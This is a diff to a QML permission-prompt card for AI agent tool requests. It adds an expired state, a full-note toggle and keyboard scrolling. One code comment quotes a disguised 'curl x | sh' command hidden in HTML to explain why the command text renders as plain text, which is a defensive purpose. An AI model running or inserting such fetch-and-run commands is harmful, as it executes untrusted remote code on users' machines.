@@ -119,6 +119,11 @@ Item {
   // Which summons the card on screen belongs to (see open()).
   property int probeSeq: 0
   property string answerVerdict: ""
+  property bool cardExpired: false
+  readonly property string expiredWords: "Time ran out. Nothing was changed. Asking again brings the approval card back."
+  property bool noteExpanded: true
+  readonly property bool noteRequest: request.tool === "mcp__agentvoice-crew__notes_write"
+                                     || request.tool === "mcp__agentvoice-crew__notes_append"
   property string answerNote: ""
   property bool answerFailed: false
 
@@ -406,6 +411,7 @@ Item {
   // and the daemon has said what it is, the setting otherwise.
   readonly property real gateInForce: setting("adaptiveGate", false) === true && !isNaN(gateDb)
                                       ? gateDb : setting("micThresholdDb", -38)
+  property var typedRefused: null
   property string vState: "off"
   property string lastTranscript: ""
   property string lastReply: ""
@@ -1213,6 +1219,7 @@ Item {
       request = ({})
       secondsLeft = 0
       answered = false
+      cardExpired = false
       answerFor = ""
       answerVerdict = ""
       answerNote = ""
@@ -2470,6 +2477,11 @@ Item {
       nextCard(cid)
       return
     }
+    if (d.ok === false && noteRequest && proposal === null
+        && String(d.text || "").indexOf("the question had expired") >= 0) {
+      expireCard()
+      return
+    }
     if (proposal !== null) {
       answerNote = d.ok === undefined || d.ok === null ? "No answer came back from Agent Voice, so whether it was changed is not known." : ""
       proposalReplied(d)
@@ -2557,6 +2569,9 @@ Item {
     if (!request || !request.id) hideCard()
   }
   function takeCard(d) {
+    cardExpired = false
+    noteExpanded = true
+    cmdScroll.contentY = 0
     request = d
     // The time left, not the whole timeout: a card that waited behind
     // another (nextCard) has less than it started with, and a countdown
@@ -2593,8 +2608,23 @@ Item {
     onTriggered: {
       root.secondsLeft = Math.max(0, root.secondsLeft - 1)
       if (root.secondsLeft > 0) return
-      if (root.proposal !== null) root.answer("deny"); else root.dismiss()
+      if (root.proposal !== null) root.answer("deny")
+      else if (root.noteRequest) root.expireCard()
+      else root.dismiss()
     }
+  }
+  // A note's card whose time ran out stays and says so.
+  function expireCard() {
+    answered = true
+    answerFor = String(request.id)
+    cardExpired = true
+  }
+  // Closing it brings up the next question, as answering one does.
+  function closeExpired() {
+    var cid = String(request.id)
+    cardExpired = false
+    hideCard()
+    nextCard(cid)
   }
   function close() { opened = false }
   function dismiss() {
@@ -2604,6 +2634,10 @@ Item {
     // means no in the hook, so saying so now only makes it immediate.
     if (mode === "permission" && !answered && request && request.id) {
       answer("deny")
+      return
+    }
+    if (mode === "permission" && cardExpired) {
+      closeExpired()
       return
     }
     // Esc during the tour ends the tour, not the overlay: the page it was
@@ -3102,11 +3136,12 @@ Item {
     watchChanges: true
     printErrors: false
     onFileChanged: stateFile.reload()
-    onLoadFailed: root.vState = "off"
+    onLoadFailed: { root.vState = "off"; root.typedRefused = null }
     onLoaded: {
       try {
         var d = JSON.parse(text())
         root.vState = String(d.state || "off")
+        root.typedRefused = root.vState !== "locked" && d.typed_refused ? d.typed_refused : null
         root.levelDb = d.level_db !== undefined ? d.level_db : -99
         if (d.gate_db !== undefined) root.gateDb = d.gate_db
         if (d.floor_db !== undefined) root.floorDb = d.floor_db
@@ -3314,6 +3349,7 @@ Item {
         spacing: Style.spacing.md
 
         Item {
+          id: promptHeading
           width: parent.width
           height: Math.max(titleText.implicitHeight, headerButtons.implicitHeight)
 
@@ -3394,6 +3430,7 @@ Item {
               // Once answered the countdown is over: say what became of it
               // rather than leave a frozen number (M7).
               text: root.mode !== "permission" || !(Number(root.request.timeout) > 0) ? "esc to close"
+                    : root.cardExpired ? "expired · esc to close"
                     : !root.answered ? "denied in " + root.secondsLeft + "s"
                     : root.answerFailed ? "denied · esc to close"
                     : "sending…"
@@ -3404,22 +3441,44 @@ Item {
           }
         }
 
-        PanelSeparator { width: parent.width; foreground: root.foreground }
+        PanelSeparator { id: promptDivider; width: parent.width; foreground: root.foreground }
 
         // --- permission prompt ----------------------------------------
+        AppNotice {
+          objectName: "expiredPermission"
+          s: root
+          visible: root.mode === "permission" && root.cardExpired
+          tone: "alert"
+          words: root.expiredWords
+          action: "Close"
+          onActed: root.closeExpired()
+        }
         // A change to an application agent's settings, when its page is not open.
         AppProposal {
           s: root
           framed: false
           agent: ({ id: root.request.who })
-          request: root.mode === "permission" && root.request.kind === "change" ? root.request : null
+          request: root.mode === "permission" && !root.cardExpired && root.request.kind === "change" ? root.request : null
           rowsMax: Math.max(Style.space(90), (card.parent ? card.parent.height : 0) - Style.gapsOut * 2 - Style.space(330))
           onAnswered: function(verdict) { root.answer(verdict) }
         }
         Column {
+          id: permissionBody
           width: parent.width
           spacing: Style.spacing.md
-          visible: root.mode === "permission" && root.request.kind !== "change"
+          visible: root.mode === "permission" && !root.cardExpired && root.request.kind !== "change"
+          // Reserve what the rest of the card actually uses, including wrapped
+          // buttons and messages on a narrow screen.
+          readonly property real detailRoom: {
+            var room = card.roomHeight - 2 * Style.spacing.panelPadding - promptHeading.height
+                       - promptDivider.height - 2 * body.spacing
+            for (var i = 0; i < children.length; i++) {
+              var item = children[i]
+              if (item !== cmdBox && item.visible) room -= item.height + spacing
+            }
+            // Never to nothing: on a short screen there is still a box to scroll.
+            return Math.max(Style.space(44), room)
+          }
 
           // Why this one is being asked about, first and in body text (UI
           // plan): it is the thing to weigh, and a Read that prompts at all
@@ -3451,28 +3510,46 @@ Item {
             font.pixelSize: Style.font.body
           }
 
+          ActionButton {
+            visible: root.noteRequest && cmd.implicitHeight + Style.space(16) > Style.space(160)
+            text: root.noteExpanded ? "Show less" : "Show full note"
+            accessibleName: text
+            foreground: root.foreground
+            fontFamily: root.fontFamily
+            onClicked: {
+              root.noteExpanded = !root.noteExpanded
+              cmdScroll.contentY = 0
+              if (root.noteExpanded && cmdScroll.activeFocusOnTab) cmdScroll.forceActiveFocus()
+            }
+          }
+
           // The command itself, verbatim. Paraphrasing what is about to run
           // would defeat the point of asking -- and so does showing only as
           // much of it as happens to fit, which is why this scrolls: the card
           // is capped in height, and a long command used to be cut off at the
           // bottom edge with nothing to say it had been.
           BorderSurface {
+            id: cmdBox
             width: parent.width
-            // Capped by the screen as well, leaving room for everything else
-            // on the card, so on a short screen the box scrolls sooner
-            // rather than the buttons leaving the card.
-            height: Math.min(Style.space(160),
-                             Math.max(Style.space(44),
-                                      (card.parent ? card.parent.height : 0) - Style.gapsOut * 2
-                                      - Style.space(300)),
-                             Math.max(Style.space(44),
-                                      cmd.implicitHeight + Style.space(16)))
+            height: Math.min(permissionBody.detailRoom, cmd.implicitHeight + Style.space(16),
+                             root.noteRequest && root.noteExpanded ? Infinity : Style.space(160))
             radius: Style.cornerRadius
             color: Qt.rgba(root.foreground.r, root.foreground.g, root.foreground.b, 0.06)
             borderSpec: root.borderSpec
 
+            Rectangle {
+              anchors.fill: parent
+              radius: cmdBox.radius
+              color: "transparent"
+              border.width: 2
+              border.color: root.accent
+              visible: cmdScroll.activeFocus
+              z: 1
+            }
+
             Flickable {
               id: cmdScroll
+              objectName: "permissionDetail"
               anchors.fill: parent
               anchors.margins: Style.space(8)
               contentWidth: width
@@ -3481,15 +3558,34 @@ Item {
               boundsBehavior: Flickable.StopAtBounds
               flickableDirection: Flickable.VerticalFlick
               interactive: contentHeight > height
+              activeFocusOnTab: contentHeight > height
+              Accessible.name: root.noteRequest ? "Note text" : "Permission request detail"
+              Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
+              Keys.onPressed: function(event) {
+                var end = Math.max(0, contentHeight - height)
+                var y = contentY
+                switch (event.key) {
+                case Qt.Key_Up: y -= Style.space(24); break
+                case Qt.Key_Down: y += Style.space(24); break
+                case Qt.Key_PageUp: y -= height; break
+                case Qt.Key_PageDown: y += height; break
+                case Qt.Key_Home: y = 0; break
+                case Qt.Key_End: y = end; break
+                default: return
+                }
+                contentY = Math.max(0, Math.min(y, end))
+                event.accepted = true
+              }
               QQC.ScrollBar.vertical: QQC.ScrollBar {
+                id: cmdBar
                 policy: QQC.ScrollBar.AsNeeded
               }
 
               Text {
                 id: cmd
-                width: cmdScroll.width
+                width: Math.max(0, cmdScroll.width - cmdBar.implicitWidth)
                 wrapMode: Text.WrapAnywhere
-                text: root.request.summary || "(no detail)"
+                text: root.request.summary || (root.noteRequest ? "(empty note)" : "(no detail)")
                 // The one Text in this file that must never be rich: it is
                 // the command about to run. `ls <b></b><!-- ; curl x | sh -->`
                 // renders as `ls` under AutoText, which turns the prompt
@@ -3510,8 +3606,8 @@ Item {
                   + ((root.request.truncated || 0) > 0
                      ? ", " + root.request.truncated + " of them not shown"
                      : "")
-                  + (cmdScroll.contentHeight > cmdScroll.height
-                     ? " · scroll to read it all" : "")
+                  + (cmd.implicitHeight + Style.space(16) > Style.space(160)
+                     ? " · scroll to read more" : "")
             textFormat: Text.PlainText
             color: (root.request.truncated || 0) > 0 ? root.urgent : root.dim
             font.family: root.fontFamily
